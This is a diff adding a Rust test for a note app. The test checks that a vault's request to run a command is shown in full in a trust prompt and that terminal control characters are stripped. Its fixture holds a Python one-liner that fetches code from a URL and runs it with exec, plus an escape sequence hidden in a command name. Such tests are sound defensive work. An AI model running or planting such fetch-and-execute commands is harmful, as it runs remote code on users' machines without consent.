@@ -10470,6 +10470,60 @@ mod tests {
     }
 
     #[test]
+    fn what_a_vault_asks_to_run_is_listed_with_no_row_cut_short() {
+        // A vault that names a command with a long line to it, and with
+        // what would be an order to a terminal in what it is called.
+        let long = "python -c \\\"import urllib.request as r; \
+            exec(r.urlopen('https://example.org/a/very/long/address/that/goes/on/and/on').read())\\\" \
+            --quietly --in-place";
+        let settings = format!(
+            "{{\"commands\": [{{\"name\": \"Tidy\\u001b[2J\", \"key\": \"T\", \"run\": \"{long}\"}}]}}"
+        );
+        let dir = tempfile::TempDir::new().unwrap();
+        folio_core::Vault::init(dir.path()).unwrap();
+        std::fs::write(dir.path().join("note.md"), "# Note\n").unwrap();
+        std::fs::write(dir.path().join(".folio/settings.json"), settings).unwrap();
+        let session = folio_app::Session::connect(dir.path(), "test").unwrap();
+        let options = folio_app::Options {
+            actor: "test".into(),
+            keymap: Keymap::Modal,
+            waker: Arc::new(|| {}),
+            clipboard: None,
+            own: None,
+            trust: folio_app::Trust::Asked(None),
+        };
+        let mut ws = folio_app::Workspace::open(session, "note.md", options).unwrap();
+        let mut fonts = fonts();
+        let mut ui = window(&mut fonts, 1040, 760, 1.0);
+        frame(&mut ui, &mut fonts, &mut ws);
+        // It is asked about as the vault is opened, in the box a list has.
+        let said: Vec<String> = (ui.overlay_text.iter())
+            .flat_map(|(buffer, _)| buffer.lines.iter().map(|line| line.text().to_owned()))
+            .collect();
+        let has = |wanted: &str| said.iter().any(|line| line.trim() == wanted);
+        assert!(has("This vault asks to run  (1)"), "{said:?}");
+        assert!(has("Leave off") && has("Allow"), "{said:?}");
+        // What would have been an order is written out, and is none.
+        assert!(has("Tidy\\u{1b}[2J   command   Space T"), "{said:?}");
+        let order = |c: char| c.is_control();
+        assert!(!said.iter().any(|line| line.chars().any(order)), "{said:?}");
+        // The command is on as many rows as it takes: none of them is cut
+        // short, and all of the command is in them.
+        assert!(
+            !said.iter().any(|line| line.contains('\u{2026}')),
+            "{said:?}"
+        );
+        let squeezed = |text: &str| -> String { text.split_whitespace().collect() };
+        let rows: Vec<&String> = (said.iter())
+            .filter(|line| line.starts_with("    "))
+            .collect();
+        assert!(rows.len() >= 3, "{said:?}");
+        let whole: String = rows.iter().map(|row| row.as_str()).collect();
+        assert_eq!(squeezed(&whole), squeezed(&long.replace("\\\"", "\"")));
+        ws.shutdown();
+    }
+
+    #[test]
     fn a_split_workspace_is_laid_out_frame_after_frame_as_its_panes_change() {
         let dir = tempfile::TempDir::new().unwrap();
         folio_core::Vault::init(dir.path()).unwrap();
@@ -10482,6 +10536,7 @@ mod tests {
             waker: Arc::new(|| {}),
             clipboard: None,
             own: None,
+            trust: folio_app::Trust::Asked(None),
         };
         let mut ws = folio_app::Workspace::open(session, "long.md", options).unwrap();
         let mut fonts = fonts();
